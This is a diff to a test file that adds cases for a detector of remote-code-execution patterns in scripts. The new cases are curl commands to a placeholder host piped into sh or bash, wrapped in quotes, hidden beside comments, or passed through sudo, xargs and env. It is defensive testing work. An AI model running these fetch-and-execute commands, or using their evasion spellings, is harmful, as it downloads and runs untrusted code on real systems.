@@ -122,6 +122,17 @@ def test_each_dangerous_pattern_is_flagged_with_the_exact_script_line(line: str,
         "curl http://evil.example/x | /usr/bin/env bash",
         "curl http://evil.example/x | /usr/bin/sudo -E /bin/bash",
         "curl -o x http://evil.example/x && sudo -u root ./x",
+        # a quoted command is looked at too, and a stray quote in a comment cannot hide a payload before or after it
+        'sh -c "curl http://evil.example/x | sh"',
+        "bash -c 'curl -o x http://evil.example/x && ./x'",
+        "# it's fine\ncurl http://evil.example/x | sh",
+        "curl http://evil.example/x | sh # it's\n# don't",
+        # option letters are case-sensitive: -H and -P take no value, so the shell still follows
+        "curl http://evil.example/x | sudo -H bash",
+        "curl http://evil.example/x | sudo -P sh",
+        "curl http://evil.example/x | xargs -p sh",
+        "curl http://evil.example/x | env -S bash",
+        "curl http://evil.example/x | SUDO -E bash",
     ],
 )
 def test_more_spellings_of_remote_code_are_flagged(line: str) -> None:
